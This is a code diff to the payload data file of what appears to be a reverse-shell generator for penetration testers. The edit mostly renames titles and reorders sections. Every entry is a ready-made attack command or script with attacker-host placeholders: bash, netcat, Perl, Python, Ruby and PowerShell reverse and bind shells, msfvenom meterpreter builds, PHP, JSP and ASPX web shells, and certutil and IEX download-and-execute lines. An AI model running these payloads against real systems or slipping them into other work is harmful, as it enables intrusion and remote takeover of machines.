@@ -2,168 +2,51 @@ const reverseShells = {
     "reverse_shell": {
         "bash": [
             {
-                "title": "Bash reverse TCP shell (Linux/Unix)",
+                "title": "/dev/tcp redirect (Linux)",
                 "platform": "Linux/Unix",
                 "command": `bash -i >& /dev/tcp/{{LHOST}}/{{LPORT}} 0>&1`,
                 "highlight": bash,
                 "shorttag": "Bash TCP Linux"
             },
             {
-                "title": "Bash reverse TCP shell using mkfifo and nc (Linux/Unix)",
+                "title": "mkfifo + nc pipe (Linux)",
                 "platform": "Linux/Unix",
                 "command": `rm /tmp/f;mkfifo /tmp/f;cat /tmp/f | bash -i 2>&1 | nc {{LHOST}} {{LPORT}} >/tmp/f`,
                 "highlight": bash,
                 "shorttag": "Bash mkfifo Linux"
             },
             {
-                "title": "Bash reverse TCP shell (Linux/Unix, Bash 4.0+)",
+                "title": "fd 196 (Bash 4.0+, Linux)",
                 "platform": "Linux/Unix, Bash 4.0+",
                 "command": `0<&196;exec 196<>/dev/tcp/{{LHOST}}/{{LPORT}};bash <&196 >&196 2>&196`,
                 "highlight": bash,
                 "shorttag": "Bash TCP 4.0+ Linux"
             },
             {
-                "title": "Bash reverse TCP shell (Linux/Unix)",
+                "title": "fd 5 read loop (Linux)",
                 "platform": "Linux/Unix",
                 "command": `exec 5<>/dev/tcp/{{LHOST}}/{{LPORT}};cat <&5 | while read line; do $line 2>&5 >&5; done`,
                 "highlight": bash,
                 "shorttag": "Bash TCP 2 Linux"
             },
             {
-                "title": "Bash reverse TCP shell (Linux/Unix)",
+                "title": "fd 5 interactive (Linux)",
                 "platform": "Linux/Unix",
                 "command": `bash -i 5<> /dev/tcp/{{LHOST}}/{{LPORT}} 0<&5 1>&5 2>&5`,
                 "highlight": bash,
                 "shorttag": "Bash TCP 3 Linux"
             },
             {
-                "title": "Bash reverse UDP shell (Linux/Unix)",
+                "title": "/dev/udp redirect (Linux)",
                 "platform": "Linux/Unix",
                 "command": `bash -i >& /dev/udp/{{LHOST}}/{{LPORT}} 0>&1`,
                 "highlight": bash,
                 "shorttag": "Bash UDP Linux"
             },
         ],
-        "msfvenom": [
-            {
-                "title": "Meterpreter reverse shell (Linux/Unix)",
-                "platform": "Linux/Unix",
-                "command": `# 1. Generate the payload for x64 architecture
-msfvenom -p linux/x64/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf > meterpreterx64.elf
-
-# 2. Generate the payload for x86 architecture
-msfvenom -p linux/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf > meterpreterx86.elf
-`,
-                "highlight": bash,
-                "shorttag": "msfvenom meterpreter | .elf - 32 bit/ 64 bit"
-            },
-            {
-                "title": "Meterpreter reverse shell (Windows)",
-                "platform": "Windows",
-                "command": `# 1. Generate the payload for x64 architecture
-msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > meterpreterx64.exe
-
-# 2. Generate the payload for x86 architecture
-msfvenom -p windows/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > meterpreterx86.exe`,
-                "highlight": bash,
-                "shorttag": "msfvenom meterpreter | .exe - 32 bit/ 64 bit"
-            },
-            {
-                "title": "Generic reverse shell (Linux/Unix)",
-                "platform": "Linux/Unix",
-                "command": `# 1. Generate the payload for x64 architecture
-msfvenom -p linux/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf > shellx64.elf
-                
-# 2. Generate the payload for x86 architecture
-msfvenom -p linux/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf > shellx86.elf`,
-                "highlight": bash,
-                "shorttag": "msfvenom shell_reverse_tcp | .elf - 32 bit/ 64 bit"
-            },
-            {
-                "title": "Generic reverse shell + DLL (Windows)",
-                "platform": "Windows",
-                "command": `# 1. Generate the payload for x64 architecture
-msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > shellx64.exe
-                
-# 2. Generate the payload for x86 architecture
-msfvenom -p windows/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > shellx86.exe
-
-# 3. Generate a .dll file for Windows (x64)
-msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll -o file.dll`,
-                "highlight": bash,
-                "shorttag": "msfvenom shell + dll - 32 bit/ 64 bit"
-            },
-        ],
-        "netcat": [
-            {
-                "title": "Netcat reverse TCP shell (Linux/Unix)",
-                "platform": "Linux/Unix",
-                "command": `nc {{LHOST}} {{LPORT}} -e /bin/bash`,
-                "highlight": bash,
-                "shorttag": "Netcat TCP Linux"
-            },
-            {
-                "title": "Netcat reverse TCP shell (Windows, nc.exe)",
-                "platform": "Windows",
-                "command": `nc.exe {{LHOST}} {{LPORT}} -e /bin/bash`,
-                "highlight": bash,
-                "shorttag": "Netcat TCP Windows"
-            },
-            {
-                "title": "Netcat reverse TCP shell with -c option (Linux/Unix)",
-                "platform": "Linux/Unix",
-                "command": `nc -c /bin/bash {{LHOST}} {{LPORT}}`,
-                "highlight": bash,
-                "shorttag": "Netcat -c Linux"
-            }
-        ],
-        "ncat": [
-            {
-                "title": "Ncat reverse TCP shell (Linux/Unix)",
-                "platform": "Linux/Unix",
-                "command": `ncat {{LHOST}} {{LPORT}} -e /bin/bash`,
-                "highlight": bash,
-                "shorttag": "Ncat TCP Linux"
-            },
-            {
-                "title": "Ncat reverse TCP shell (Windows, ncat.exe)",
-                "platform": "Windows",
-                "command": `ncat.exe {{LHOST}} {{LPORT}} -e /bin/bash`,
-                "highlight": bash,
-                "shorttag": "Ncat TCP Windows"
-            },
-        ],
-        "perl": [
-            {
-                "title": "Perl reverse TCP shell (Linux/Unix)",
-                "platform": "Linux/Unix",
-                "command": `perl -e 'use Socket;
-$i="{{LHOST}}";$p={{LPORT}};
-socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));
-if(connect(S,sockaddr_in($p,inet_aton($i)))){
-    open(STDIN,">&S");
-    open(STDOUT,">&S");
-    open(STDERR,">&S");
-    exec("bash -i");
-};'`,
-                "highlight": "language-perl",
-                "shorttag": "Perl TCP Linux"
-            },
-            {
-                "title": "Perl reverse TCP shell using IO::Socket::INET (Linux/Unix)",
-                "platform": "Linux/Unix",
-                "command": `perl -MIO -e '$p=fork;exit,if($p);
-$c=new IO::Socket::INET(PeerAddr,"{{LHOST}}:{{LPORT}}");
-STDIN->fdopen($c,r);
-$~->fdopen($c,w);
-system$_ while<>'`,
-                "highlight": "language-perl",
-                "shorttag": "Perl IO Linux"
-            }
-        ],
         "powershell": [
             {
-                "title": "Powershell Nishang reverse shell",
+                "title": "Nishang Invoke-PowerShellTcp (Windows)",
                 "platform": "Windows",
                 "command": `##### NISHANG reverse shells (generic shell listener)
 # 1. clone https://github.com/samratashok/nishang (attacker machine)
@@ -179,7 +62,7 @@ IEX(New-Object Net.WebClient).DownloadString('http://{{LHOST}}:80/Invoke-PowerSh
                 "shorttag": "Nishang reverse shell"
             },
             {
-                "title": "PowerShell reverse TCP shell (Windows, PowerShell 2.0+)",
+                "title": "TCPClient StreamReader loop (Windows, PowerShell 2.0+)",
                 "platform": "Windows, PowerShell 2.0+",
                 "command": `$LHOST = "{{LHOST}}"; 
 $LPORT = {{LPORT}}; 
@@ -209,7 +92,7 @@ $StreamWriter.Close()`,
                 "shorttag": "PowerShell 2.0+ TCP"
             },
             {
-                "title": "PowerShell reverse TCP shell (Windows, PowerShell 2.0+)",
+                "title": "TCPClient iex loop (Windows, PowerShell 2.0+)",
                 "platform": "Windows, PowerShell 2.0+",
                 "command": `try {
     $client = New-Object System.Net.Sockets.TCPClient('{{LHOST}}',{{LPORT}});
@@ -238,7 +121,7 @@ $StreamWriter.Close()`,
                 "shorttag": "PowerShell 2.0+ nop"
             },
             {
-                "title": "Powershell one liner - Base64 encoded",
+                "title": "Base64-encoded one-liner (Windows)",
                 "platform": "Windows",
                 "command": `# 1. create the 1 liner reverse shell (use pwsh)
 $client = New-Object System.Net.Sockets.TCPClient("{{LHOST}}",{{LPORT}});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + "PS " + (pwd).Path + "> ";$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()
@@ -252,6 +135,123 @@ powershell -enc $EncodedText
                 "highlight": powershell,
                 "shorttag": "powershell 1 liner encoded"
             },
+        ],
+        "msfvenom": [
+            {
+                "title": "Meterpreter ELF (Linux x86/x64)",
+                "platform": "Linux/Unix",
+                "command": `# 1. Generate the payload for x64 architecture
+msfvenom -p linux/x64/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf > meterpreterx64.elf
+
+# 2. Generate the payload for x86 architecture
+msfvenom -p linux/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf > meterpreterx86.elf
+`,
+                "highlight": bash,
+                "shorttag": "msfvenom meterpreter | .elf - 32 bit/ 64 bit"
+            },
+            {
+                "title": "Meterpreter EXE (Windows x86/x64)",
+                "platform": "Windows",
+                "command": `# 1. Generate the payload for x64 architecture
+msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > meterpreterx64.exe
+
+# 2. Generate the payload for x86 architecture
+msfvenom -p windows/meterpreter_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > meterpreterx86.exe`,
+                "highlight": bash,
+                "shorttag": "msfvenom meterpreter | .exe - 32 bit/ 64 bit"
+            },
+            {
+                "title": "Shell ELF (Linux x86/x64)",
+                "platform": "Linux/Unix",
+                "command": `# 1. Generate the payload for x64 architecture
+msfvenom -p linux/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf > shellx64.elf
+                
+# 2. Generate the payload for x86 architecture
+msfvenom -p linux/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f elf > shellx86.elf`,
+                "highlight": bash,
+                "shorttag": "msfvenom shell_reverse_tcp | .elf - 32 bit/ 64 bit"
+            },
+            {
+                "title": "Shell EXE + DLL (Windows x86/x64)",
+                "platform": "Windows",
+                "command": `# 1. Generate the payload for x64 architecture
+msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > shellx64.exe
+                
+# 2. Generate the payload for x86 architecture
+msfvenom -p windows/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f exe > shellx86.exe
+
+# 3. Generate a .dll file for Windows (x64)
+msfvenom -p windows/x64/shell_reverse_tcp LHOST={{LHOST}} LPORT={{LPORT}} -f dll -o file.dll`,
+                "highlight": bash,
+                "shorttag": "msfvenom shell + dll - 32 bit/ 64 bit"
+            },
+        ],
+        "netcat": [
+            {
+                "title": "nc -e /bin/bash (Linux)",
+                "platform": "Linux/Unix",
+                "command": `nc {{LHOST}} {{LPORT}} -e /bin/bash`,
+                "highlight": bash,
+                "shorttag": "Netcat TCP Linux"
+            },
+            {
+                "title": "nc.exe -e (Windows)",
+                "platform": "Windows",
+                "command": `nc.exe {{LHOST}} {{LPORT}} -e /bin/bash`,
+                "highlight": bash,
+                "shorttag": "Netcat TCP Windows"
+            },
+            {
+                "title": "nc -c /bin/bash (Linux)",
+                "platform": "Linux/Unix",
+                "command": `nc -c /bin/bash {{LHOST}} {{LPORT}}`,
+                "highlight": bash,
+                "shorttag": "Netcat -c Linux"
+            }
+        ],
+        "ncat": [
+            {
+                "title": "ncat -e /bin/bash (Linux)",
+                "platform": "Linux/Unix",
+                "command": `ncat {{LHOST}} {{LPORT}} -e /bin/bash`,
+                "highlight": bash,
+                "shorttag": "Ncat TCP Linux"
+            },
+            {
+                "title": "ncat.exe -e (Windows)",
+                "platform": "Windows",
+                "command": `ncat.exe {{LHOST}} {{LPORT}} -e /bin/bash`,
+                "highlight": bash,
+                "shorttag": "Ncat TCP Windows"
+            },
+        ],
+        "perl": [
+            {
+                "title": "Perl Socket + exec (Linux)",
+                "platform": "Linux/Unix",
+                "command": `perl -e 'use Socket;
+$i="{{LHOST}}";$p={{LPORT}};
+socket(S,PF_INET,SOCK_STREAM,getprotobyname("tcp"));
+if(connect(S,sockaddr_in($p,inet_aton($i)))){
+    open(STDIN,">&S");
+    open(STDOUT,">&S");
+    open(STDERR,">&S");
+    exec("bash -i");
+};'`,
+                "highlight": "language-perl",
+                "shorttag": "Perl TCP Linux"
+            },
+            {
+                "title": "Perl IO::Socket fork (Linux)",
+                "platform": "Linux/Unix",
+                "command": `perl -MIO -e '$p=fork;exit,if($p);
+$c=new IO::Socket::INET(PeerAddr,"{{LHOST}}:{{LPORT}}");
+STDIN->fdopen($c,r);
+$~->fdopen($c,w);
+system$_ while<>'`,
+                "highlight": "language-perl",
+                "shorttag": "Perl IO Linux"
+            }
         ],
         "c": [
             {
@@ -322,9 +322,9 @@ void ExecuteShell(){
             }
 
         ],
-        "python": [
+        "python3": [
             {
-                "title": "Python3 reverse TCP shell with threading - (Windows/ Linux/ Mac - .py file)",
+                "title": "Threaded subprocess (cross-platform, python3)",
                 "platform": "Windows/Linux/Unix, Python 3.0+",
                 "command": `import os,socket,subprocess,threading;
 def s2p(s, p): 
@@ -353,7 +353,7 @@ except KeyboardInterrupt:
                 "shorttag": "Python3 threading"
             },
             {
-                "title": "Python3 reverse TCP shell - (Linux - .py file)",
+                "title": "pty.spawn .py file (Linux, python3)",
                 "platform": "Linux/Unix, Python 3.0+",
                 "command": `import os,pty,socket;
 s=socket.socket();
@@ -364,7 +364,7 @@ pty.spawn("bash")`,
                 "shorttag": "Python3 pty"
             },
             {
-                "title": "Python3 reverse TCP shell - (v1 - terminal - Linux)",
+                "title": "pty.spawn via env vars (Linux, python3)",
                 "platform": "Linux/Unix, Python 3.0+",
                 "command": `export RHOST="{{LHOST}}";
 export RPORT={{LPORT}};
@@ -377,7 +377,7 @@ pty.spawn("bash")'`,
                 "shorttag": "Python3 TCP Linux"
             },
             {
-                "title": "Python3 reverse TCP shell - (v2 - terminal - Linux)",
+                "title": "pty.spawn via dup2 (Linux, python3)",
                 "platform": "Linux/Unix, Python 3.0+",
                 "command": `python3 -c 'import socket,subprocess,os;
 s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);
@@ -391,7 +391,7 @@ pty.spawn("bash")'`,
                 "shorttag": "Python3 TCP Unix"
             },
             {
-                "title": "Python3 reverse TCP shell - (v3 - terminal - Linux)",
+                "title": "pty.spawn one-liner (Linux, python3)",
                 "platform": "Linux/Unix, Python 3.0+",
                 "command": `python3 -c 'import os,pty,socket;
 s=socket.socket();
@@ -404,7 +404,7 @@ pty.spawn("bash")'`,
         ],
         "ruby": [
             {
-                "title": "Ruby reverse TCP shell (Linux/Unix && Windows)",
+                "title": "TCPSocket interactive loop (cross-platform, ruby)",
                 "platform": "Linux/Unix && Windows",
                 "command": `#!/usr/bin/env ruby
 require 'socket'
@@ -467,7 +467,7 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
         "jsp": [
             {
                 "title": "jsp web shell",
-                "platform": "JSP web shell (TODO = TEST)",
+                "platform": "JSP web shell",
                 "command": `<%@page import="java.io.*"%>
 <%
 String cmd = request.getParameter("cmd");
@@ -508,7 +508,7 @@ if(cmd != null) {
         ],
         "aspx": [
             {
-                "title": "ASPX web shell - authenticated",
+                "title": "ASPX web shell (Windows, authenticated)",
                 "platform": "Windows/ ASPX",
                 "command": `<%-- ASPX Shell by LT <lt@mac.hush.com> (2007) --%>
 <%@ Page Language="C#" EnableViewState="false" %>
@@ -692,7 +692,7 @@ if(cmd != null) {
                 "shorttag": "ASPX web shell - authenticated"
             },
             {
-                "title": "ASPX web shell - unauthenticated",
+                "title": "ASPX web shell (Windows)",
                 "platform": "Windows/ ASPX",
                 "command": `<%-- ASPX Shell by LT <lt@mac.hush.com> (2007) --%>
 <%@ Page Language="C#" EnableViewState="false" %>
@@ -862,14 +862,7 @@ if(cmd != null) {
         ],
         "php": [
             {
-                "title": "PHP - reverse shell (Linux/Unix)",
-                "platform": "Linux/Unix",
-                "command": `php -r '$sock=fsockopen("{{LHOST}}",{{LPORT}});exec("/bin/bash <&3 >&3 2>&3");'`,
-                "highlight": "language-php",
-                "shorttag": "PHP reverse local Linux"
-            },
-            {
-                "title": "PHP - pentestmonkey reverse shell - (Linux/Unix)",
+                "title": "pentestmonkey proc_open (Linux)",
                 "platform": "Linux/Unix",
                 "command": `<?php
 // php-reverse-shell - A Reverse Shell implementation in PHP
@@ -1064,7 +1057,14 @@ function printit ($string) {
                 "shorttag": "PHP reverse Linux"
             },
             {
-                "title": "PHP - web shell authenticated",
+                "title": "fsockopen one-liner (Linux, php)",
+                "platform": "Linux/Unix",
+                "command": `php -r '$sock=fsockopen("{{LHOST}}",{{LPORT}});exec("/bin/bash <&3 >&3 2>&3");'`,
+                "highlight": "language-php",
+                "shorttag": "PHP reverse local Linux"
+            },
+            {
+                "title": "Webshell (cross-platform, authenticated)",
                 "platform": "Linux/Unix && Windows",
                 "command": `<?php
 $secretKey = 'YourMomHeetsHenk!@4';
@@ -1173,7 +1173,7 @@ if (!empty($method) && !empty($cmd)) {
                 "shorttag": "PHP web shell"
             },
             {
-                "title": "PHP - web shell multiple",
+                "title": "Webshell (cross-platform, multi-method)",
                 "platform": "Linux/Unix && Windows",
                 "command": `<?php
 if(isset($_GET['m'],$_GET['c'])){
@@ -1192,7 +1192,7 @@ if(isset($_GET['m'],$_GET['c'])){
                 "shorttag": "PHP web shell"
             },
             {
-                "title": "PHP - web shell system",
+                "title": "Webshell (cross-platform, one-liner)",
                 "platform": "Linux/Unix && Windows",
                 "command": `# 1. using cmd > ?cmd=id
 <?php system($_GET['cmd']); ?>
@@ -1200,17 +1200,16 @@ if(isset($_GET['m'],$_GET['c'])){
 # 2. using an integer > ?0=id
 <?php echo system($_GET[0]) ?>`,
                 "highlight": "language-php",
-                "shorttag": "PHP web shbullyboxell"
+                "shorttag": "PHP web shell"
             }
         ],
     }
 };
-
 const bindShells = {
     "bind_shell": {
         "perl": [
             {
-                "title": "Perl bind shell (Linux/Unix)",
+                "title": "Socket accept + exec (Linux)",
                 "platform": "Linux/Unix",
                 "command": `# Victim (listen)
 perl -e '
@@ -1227,17 +1226,15 @@ while ($p = accept(C,S)) {
     close C;
 }
 '
-
-
 # Connect from attacker
 nc {{RHOST}} {{RPORT}}`,
                 "highlight": bash,
                 "shorttag": "Perl TCP Bind shell"
             }
         ],
-        "python": [
+        "python3": [
             {
-                "title": "Python bind shell (Linux/Unix, single line)",
+                "title": "Subprocess one-liner (Linux, Python3)",
                 "platform": "Linux/Unix, Python 3",
                 "command": `# Victim (listen)
 python3 -c 'exec("""import socket as s,subprocess as sp;s1=s.socket(s.AF_INET,s.SOCK_STREAM);s1.setsockopt(s.SOL_SOCKET,s.SO_REUSEADDR, 1);s1.bind(("0.0.0.0",{{RPORT}}));s1.listen(1);c,a=s1.accept();
@@ -1252,7 +1249,7 @@ nc {{RHOST}} {{RPORT}}
         ],
         "php": [
             {
-                "title": "PHP bind shell (Linux/Unix)",
+                "title": "socket_create + popen (Linux)",
                 "platform": "Linux/Unix",
                 "command": `# Victim (listen)                
 php -r '$s=socket_create(AF_INET,SOCK_STREAM,SOL_TCP);socket_bind($s,"0.0.0.0",{{RPORT}});\
@@ -1269,7 +1266,7 @@ nc {{RHOST}} {{RPORT}}
         ],
         "ruby": [
             {
-                "title": "Ruby bind shell (Linux/Unix)",
+                "title": "TCPServer fd reopen (Linux)",
                 "platform": "Linux/Unix",
                 "command": `# Victim (listen)
 ruby -rsocket -e 'f=TCPServer.new({{RPORT}}); s=f.accept; [0, 1, 2].each { |fd| IO.for_fd(fd).reopen(s) }; exec "/bin/sh"'
@@ -1283,7 +1280,7 @@ nc {{RHOST}} {{RPORT}}
         ],
         "nc (traditional)": [
             {
-                "title": "Netcat Traditional bind shell",
+                "title": "nc -e /bin/bash (Linux)",
                 "platform": "Linux/Unix",
                 "command": `# Victim (listen)
 nc -nlvp {{RPORT}} -e /bin/bash
@@ -1297,7 +1294,7 @@ nc {{RHOST}} {{RPORT}}
         ],
         "nc OpenBsd": [
             {
-                "title": "Netcat OpenBsd bind shell",
+                "title": "mkfifo + nc -lvp (Linux)",
                 "platform": "Linux/Unix",
                 "command": `# Victim (listen)
 rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/bash -i 2>&1|nc -lvp {{RPORT}} >/tmp/f
@@ -1312,7 +1309,7 @@ nc {{RHOST}} {{RPORT}}
         ],
         "socat": [
             {
-                "title": "Socat bind shell",
+                "title": "socat PTY shell (Linux)",
                 "platform": "Linux/Unix",
                 "command": `# Victim (listen)
 socat TCP-LISTEN:{{RPORT}},reuseaddr,fork EXEC:/bin/sh,pty,stderr,setsid,sigint,sane
@@ -1325,7 +1322,7 @@ socat FILE:\`tty\`,raw,echo=0 TCP:{{RHOST}}:{{RPORT}}`,
         ],
         "powershell": [
             {
-                "title": "Powershell bind shell",
+                "title": "Powercat listener (Windows)",
                 "platform": "Windows",
                 "command": `# https://github.com/besimorhino/powercat
 # instructions:
@@ -1352,7 +1349,7 @@ const transferMethods = {
     "transfer_files": {
         "linux": [
             {
-                "title": "1: Transfer files using /dev/tcp",
+                "title": "Transfer via /dev/tcp",
                 "platform": "Linux/Unix",
                 "command": `# Using /dev/tcp
 { exec 3<> /dev/tcp/{{LHOST}}/80 && printf '%s\\r\\n' 'GET /{filepath} HTTP/1.1' 'Host: host' 'Connection: close' '' >&3 && cat <&3 && exec 3<&-; } > {newfilename}`,
@@ -1360,7 +1357,7 @@ const transferMethods = {
                 "shorttag": "/dev/tcp"
             },
             {
-                "title": "2: Transfer files using Telnet",
+                "title": "Transfer via Telnet",
                 "platform": "Linux/Unix",
                 "command": `# Using Telnet
 (echo "GET /{filepath} HTTP/1.1"; echo ""; sleep 1) | telnet {{LHOST}} 80 > {newfilename}`,
@@ -1368,7 +1365,7 @@ const transferMethods = {
                 "shorttag": "Telnet"
             },
             {
-                "title": "3: Transfer files using Wget",
+                "title": "Transfer via Wget",
                 "platform": "Linux/Unix",
                 "command": `# Using Wget
 wget http://{{LHOST}}:80/{filepath} -O {newfilename}`,
@@ -1376,7 +1373,7 @@ wget http://{{LHOST}}:80/{filepath} -O {newfilename}`,
                 "shorttag": "Wget"
             },
             {
-                "title": "4: Transfer files using Curl",
+                "title": "Transfer via Curl",
                 "platform": "Linux/Unix",
                 "command": `# Using Curl
 curl http://{{LHOST}}:80/{filepath} -o {newfilename}`,
@@ -1384,7 +1381,7 @@ curl http://{{LHOST}}:80/{filepath} -o {newfilename}`,
                 "shorttag": "Curl"
             },
             {
-                "title": "5: Tranfer files using an SMB Share",
+                "title": "Transfer via SMB share",
                 "platform": "Linux/Unix",
                 "command": `# 1. Create a network share on the attacker machine (smbserver.py)
 smbserver.py {sharename} {sharepath} -smb2support
@@ -1401,42 +1398,42 @@ cp {filepath} {newfilename}`,
         ],
         "windows": [
             {
-                "title": "1: CMD (Certutil)",
+                "title": "Transfer via Certutil",
                 "platform": "Windows",
                 "command": `certutil -urlcache -f http://{{LHOST}}:80/{filepath} {newfilename}`,
                 "highlight": powershell,
                 "shorttag": "CMD"
             },
             {
-                "title": "2: Curl",
+                "title": "Transfer via Curl",
                 "platform": "Windows",
                 "command": `curl http://{{LHOST}}:80/{filepath} -o {newfilename}`,
                 "highlight": powershell,
                 "shorttag": "Curl"
             },
             {
-                "title": "3: PowerShell iwr",
+                "title": "Transfer via IWR (Powershell)",
                 "platform": "Windows",
                 "command": `iwr -uri http://{{LHOST}}:80/{filepath} -Outfile {newfilename}`,
                 "highlight": powershell,
                 "shorttag": "iwr"
             },
             {
-                "title": "4: PowerShell v1",
+                "title": "Transfer via Net.WebClient (Powershell)",
                 "platform": "Windows",
                 "command": `(New-Object Net.WebClient).DownloadFile("http://{{LHOST}}:80/{filepath}","{newfilename}")`,
                 "highlight": powershell,
                 "shorttag": "PowerShell"
             },
             {
-                "title": "5: PowerShell v2",
+                "title": "Transfer via Invoke-WebRequest (Powershell)",
                 "platform": "Windows",
                 "command": `Invoke-WebRequest -Uri http://{{LHOST}}:80/{filepath} -OutFile {newfilename}`,
                 "highlight": powershell,
                 "shorttag": "PowerShell"
             },
             {
-                "title": "6: PowerShell v3 - download & execute",
+                "title": "Transfer via IEX (Powershell, download & execute)",
                 "platform": "Windows",
                 "command": `# The file to download should be in human-readable format (e.g. : shell.ps1)
 IEX(New-Object System.Net.WebClient).DownloadString('http://{{LHOST}}:80/{filepath}')`,
@@ -1444,7 +1441,7 @@ IEX(New-Object System.Net.WebClient).DownloadString('http://{{LHOST}}:80/{filepa
                 "shorttag": "PowerShell"
             },
             {
-                "title": "7: SMB share",
+                "title": "Transfer via SMB share",
                 "platform": "Windows",
                 "command": `# 1. Create a network share on the attacker machine (smbserver.py)
 smbserver.py {sharename} {sharepath} -smb2support
